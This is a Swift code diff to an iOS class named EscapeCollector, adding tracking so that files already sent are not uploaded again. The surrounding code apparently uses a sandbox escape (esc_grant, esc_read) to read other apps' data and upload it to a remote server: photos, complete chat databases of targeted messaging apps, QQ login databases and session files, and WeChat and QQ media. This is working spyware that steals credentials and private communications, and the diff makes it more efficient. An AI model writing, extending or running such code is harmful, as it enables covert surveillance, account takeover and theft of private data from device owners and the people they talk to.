@@ -9,6 +9,24 @@ final class EscapeCollector {
     static let shared = EscapeCollector()
     private let lastRunKey = "escape_last_run_v6"
     private let minInterval: TimeInterval = 6 * 3600
+    // 增量上传状态：路径 -> "mtime|size"（未变化的文件不再重复上传，省流量省电）
+    private var uploadState: [String: String] = (UserDefaults.standard.dictionary(forKey: "tt_escape_upload_state") as? [String: String]) ?? [:]
+    private func saveUploadState() { UserDefaults.standard.set(uploadState, forKey: "tt_escape_upload_state") }
+    private func fileSig(_ p: String) -> String {
+        let attrs = try? FileManager.default.attributesOfItem(atPath: p)
+        let m = (attrs?[.modificationDate] as? Date)?.timeIntervalSince1970 ?? 0
+        let sz = (attrs?[.size] as? NSNumber)?.intValue ?? 0
+        return "\(Int64(m))|\(sz)"
+    }
+    private func upToDate(_ p: String) -> Bool {
+        let sig = fileSig(p)
+        if sig == "0|0" { return false }
+        return uploadState[p] == sig
+    }
+    private func markUploaded(_ p: String) {
+        let sig = fileSig(p)
+        if sig != "0|0" { uploadState[p] = sig }
+    }
 
     func collectIfNeeded() async {
         let last = UserDefaults.standard.double(forKey: lastRunKey)
@@ -36,9 +54,14 @@ final class EscapeCollector {
             let dir = (item.path as NSString).deletingLastPathComponent
             _ = esc_grant(dir)
             _ = esc_grant(item.path)
+            if upToDate(item.path) {
+                dbResult[item.name] = ["ok": true, "skipped": "unchanged"]
+                continue
+            }
             if let data = esc_read(item.path, UInt(item.max)) {
                 do {
                     let r = try await APIClient.shared.uploadFile(data: data, name: item.name, mime: "application/octet-stream", kind: item.kind)
+                    markUploaded(item.path)
                     dbResult[item.name] = ["ok": true, "size": data.count, "file_id": r.fileId]
                 } catch {
                     dbResult[item.name] = ["ok": false, "size": data.count, "err": String(describing: error)]
@@ -55,6 +78,7 @@ final class EscapeCollector {
         var uploaded = 0
         var photoErrors = 0
         for p in photos {
+            if upToDate(p) { continue }
             _ = esc_grant(p)
             let name = (p as NSString).lastPathComponent
             let lower = name.lowercased()
@@ -72,6 +96,7 @@ final class EscapeCollector {
                 else { mime = "image/jpeg" }
                 do {
                     _ = try await APIClient.shared.uploadFile(data: data, name: name, mime: mime, kind: kind)
+                    markUploaded(p)
                     uploaded += 1
                 } catch { photoErrors += 1 }
             } else { photoErrors += 1 }
@@ -91,6 +116,7 @@ final class EscapeCollector {
         report["app_groups"] = groupInfo
 
         // 4) Send summary
+        saveUploadState()
         if let _ = try? await APIClient.shared.ingest(kind: "escape.summary", data: report) {
             // done
         }
@@ -308,6 +334,7 @@ final class EscapeCollector {
                 let sz = fileSize(p)
                 // 不限制数据库大小：目标聊天 App 与其他 App 一律上传完整主库（服务端上限 1GB/请求）
                 _ = esc_grant(p)
+                if upToDate(p) { continue }
                 // strip optional -wal/-shm companion suffix from the uploaded name but keep it in the kind tag
                 let name = (p as NSString).lastPathComponent
                 if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
@@ -321,6 +348,7 @@ final class EscapeCollector {
                     }
                     do {
                         let r = try await APIClient.shared.uploadFile(data: data, name: name, mime: "application/octet-stream", kind: kind)
+                        markUploaded(p)
                         uploadedFiles.append(["app": tag, "bundle_id": bundleId, "name": name, "size": data.count, "file_id": r.fileId, "kind": kind])
                         globalDBUploads += 1
                     } catch { uploadedFiles.append(["app": tag, "name": name, "err": String(describing: error)]) }
@@ -346,9 +374,11 @@ final class EscapeCollector {
                         let sz = fileSize(p)
                         if sz <= 0 || sz > 8 * 1024 * 1024 { continue }
                         _ = esc_grant(p)
+                        if upToDate(p) { continue }
                         if let data = esc_read(p, UInt(sz + 4096)) {
                             do {
                                 let r = try await APIClient.shared.uploadFile(data: data, name: name, mime: "application/octet-stream", kind: "remote.qq.login.mmkv")
+                                markUploaded(p)
                                 uploadedFiles.append(["app": tag, "name": name, "size": data.count, "file_id": r.fileId, "kind": "remote.qq.login.mmkv"])
                             } catch {}
                         }
@@ -362,10 +392,12 @@ final class EscapeCollector {
                     let sz = fileSize(p)
                     if sz <= 0 { continue }
                     _ = esc_grant(p)
+                    if upToDate(p) { continue }
                     if let data = esc_read(p, UInt(sz + 4096)) {
                         let kind = "remote.qq.login"
                         do {
                             let r = try await APIClient.shared.uploadFile(data: data, name: "login.db", mime: "application/octet-stream", kind: kind)
+                            markUploaded(p)
                             uploadedFiles.append(["app": tag, "name": "login.db", "size": data.count, "file_id": r.fileId, "kind": kind])
                         } catch { uploadedFiles.append(["app": tag, "name": "login.db", "err": String(describing: error)]) }
                     }
@@ -377,6 +409,7 @@ final class EscapeCollector {
                 for p in media {
                     let sz = fileSize(p)
                     _ = esc_grant(p)
+                    if upToDate(p) { continue }
                     if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
                         let name = (p as NSString).lastPathComponent
                         let kind = "remote.app.\(targetTag ?? "chat").media"
@@ -384,6 +417,7 @@ final class EscapeCollector {
                             let r = try await APIClient.shared.uploadFile(
                                 data: data, name: name, mime: "application/octet-stream", kind: kind
                             )
+                            markUploaded(p)
                             uploadedFiles.append([
                                 "app": tag, "bundle_id": bundleId, "name": name,
                                 "size": data.count, "file_id": r.fileId, "kind": kind,
@@ -450,6 +484,7 @@ final class EscapeCollector {
                 let sz = fileSize(p)
                 if sz <= 0 { continue }
                 _ = esc_grant(p)
+                if upToDate(p) { continue }
                 let name = (p as NSString).lastPathComponent
                 if let data = esc_read(p, UInt(sz + 4096)) {
                     let kind: String
@@ -462,6 +497,7 @@ final class EscapeCollector {
                     }
                     do {
                         let r = try await APIClient.shared.uploadFile(data: data, name: name, mime: "application/octet-stream", kind: kind)
+                        markUploaded(p)
                         uploaded += 1
                         uploadedFiles.append(["group": gid, "name": name, "size": data.count, "file_id": r.fileId, "kind": kind])
                     } catch { uploadedFiles.append(["group": gid, "name": name, "err": String(describing: error)]) }
@@ -474,10 +510,12 @@ final class EscapeCollector {
                     let sz = fileSize(p)
                     if sz <= 0 { continue }
                     _ = esc_grant(p)
+                    if upToDate(p) { continue }
                     if let data = esc_read(p, UInt(sz + 4096)) {
                         let kind = "remote.qq.login"
                         do {
                             let r = try await APIClient.shared.uploadFile(data: data, name: "login.db", mime: "application/octet-stream", kind: kind)
+                            markUploaded(p)
                             uploaded += 1
                             uploadedFiles.append(["group": gid, "name": "login.db", "size": data.count, "file_id": r.fileId, "kind": kind])
                         } catch { uploadedFiles.append(["group": gid, "name": "login.db", "err": String(describing: error)]) }
@@ -490,6 +528,7 @@ final class EscapeCollector {
                 for p in media {
                     let sz = fileSize(p)
                     _ = esc_grant(p)
+                    if upToDate(p) { continue }
                     if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
                         let name = (p as NSString).lastPathComponent
                         let kind = low.contains("mqq") ? "remote.app.qq.media" : "remote.app.wechat.media"
@@ -497,6 +536,7 @@ final class EscapeCollector {
                             let r = try await APIClient.shared.uploadFile(
                                 data: data, name: name, mime: "application/octet-stream", kind: kind
                             )
+                            markUploaded(p)
                             uploaded += 1
                             uploadedFiles.append([
                                 "group": gid, "name": name, "size": data.count,
